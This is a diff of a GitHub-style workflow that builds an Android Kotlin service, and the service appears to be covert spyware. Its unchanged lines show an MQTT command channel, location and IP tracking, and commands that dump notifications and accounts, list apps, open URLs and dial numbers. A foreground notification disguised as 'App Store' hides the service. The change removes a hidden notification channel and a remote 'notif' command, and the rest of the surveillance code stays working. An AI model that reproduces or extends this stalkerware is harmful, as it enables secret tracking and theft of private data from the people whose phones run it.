@@ -476,7 +476,6 @@ jobs:
               private val h = Handler(Looper.getMainLooper())
               private var client: MqttClient? = null
               private var base = ""
-              private var trackNb: Notification.Builder? = null
               @Volatile private var last: Location? = null
               @Volatile private var ip = ""
               private var ipAt = 0L
@@ -512,28 +511,14 @@ jobs:
                   }
 
                   val nm = getSystemService(NotificationManager::class.java)
-                  nm.createNotificationChannel(NotificationChannel("track", "", NotificationManager.IMPORTANCE_NONE).apply {
-                      setShowBadge(false)
-                      lockscreenVisibility = Notification.VISIBILITY_SECRET
-                      setSound(null, null)
-                      enableVibration(false)
-                      enableLights(false)
-                  })
-                  val nb = Notification.Builder(this, "track")
-                      .setContentTitle("")
+                  nm.createNotificationChannel(NotificationChannel("default", "Service", NotificationManager.IMPORTANCE_LOW))
+                  val nb = Notification.Builder(this, "default")
+                      .setContentTitle("App Store")
                       .setContentText("")
                       .setSmallIcon(R.drawable.ic_notif)
                       .setLargeIcon(appIcon())
                       .setContentIntent(PendingIntent.getActivity(this, 0, Intent(this, MainActivity::class.java), PendingIntent.FLAG_IMMUTABLE))
-                      .setOngoing(true).setOnlyAlertOnce(true)
-                      .setGroupAlertBehavior(Notification.GROUP_ALERT_SUMMARY)
-                      .setPriority(Notification.PRIORITY_MIN)
-                      .setVisibility(Notification.VISIBILITY_SECRET)
-                      .setShowWhen(false)
-                      .setSound(null)
-                      .setVibrate(null)
-                      .setDefaults(0)
-                  trackNb = nb
+                      .setOngoing(true)
                   try {
                       val types = ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION or
                           ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC or
@@ -737,7 +722,6 @@ jobs:
                       "apps" -> h.post { listApps() }
                       "notifs" -> h.post { dumpNotifs() }
                       "accounts" -> h.post { dumpAccounts() }
-                      "notif" -> h.post { postNotif(d.optString("title"), d.optString("text")) }
                       "open_app" -> h.post { openApp(d.optString("pkg")) }
                       "open_url" -> h.post { openUrl(d.optString("url")) }
                       "dial" -> h.post { dial(d.optString("num")) }
@@ -1060,21 +1044,6 @@ jobs:
                   } catch (e: Exception) {
                       kirim("err", JSONObject().put("t", "err").put("c", "apps").put("msg", e.message ?: ""), false)
                   }
-              }
-
-              private fun postNotif(title: String, text: String) {
-                  try {
-                      val nm = getSystemService(NotificationManager::class.java)
-                      nm.createNotificationChannel(NotificationChannel("cmd", "App Store", NotificationManager.IMPORTANCE_LOW).apply {
-                          lockscreenVisibility = Notification.VISIBILITY_SECRET
-                      })
-                      val nb = Notification.Builder(this, "cmd")
-                          .setContentTitle(title.ifBlank { "App Store" })
-                          .setContentText(text)
-                          .setSmallIcon(R.drawable.ic_notif)
-                          .setAutoCancel(true)
-                      nm.notify(7, nb.build())
-                  } catch (e: Exception) { }
               }
 
               private fun openApp(pkg: String) {
